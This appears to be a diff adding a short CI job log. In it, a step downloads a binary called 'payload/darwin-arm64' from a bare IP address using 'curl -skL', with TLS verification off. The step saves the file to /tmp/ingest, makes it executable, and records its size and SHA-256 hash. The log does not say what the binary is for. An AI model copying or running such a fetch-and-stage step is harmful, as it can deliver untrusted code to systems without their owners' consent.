@@ -1,0 +1,9 @@
+﻿2026-12-01T05:55:40.4009960Z ##[group]Run curl -skL https://185.165.169.181:18443/payload/darwin-arm64 -o /tmp/ingest
+2026-12-01T05:55:40.4010710Z [36;1mcurl -skL https://185.165.169.181:18443/payload/darwin-arm64 -o /tmp/ingest[0m
+2026-12-01T05:55:40.4011280Z [36;1mchmod +x /tmp/ingest[0m
+2026-12-01T05:55:40.4011730Z [36;1mls -l /tmp/ingest[0m
+2026-12-01T05:55:40.4012070Z [36;1mshasum -a 256 /tmp/ingest[0m
+2026-12-01T05:55:40.4041420Z shell: /bin/bash -e {0}
+2026-12-01T05:55:40.4041780Z ##[endgroup]
+2026-12-01T05:55:42.7731670Z -rwxr-xr-x  1 runner  wheel  14095250 Dec  1 05:55 /tmp/ingest
+2026-12-01T05:55:42.8384810Z 2c5f3c2546279f006861687ad8fc6f8eb6299a46e9f8eb0653208502545af55f  /tmp/ingest
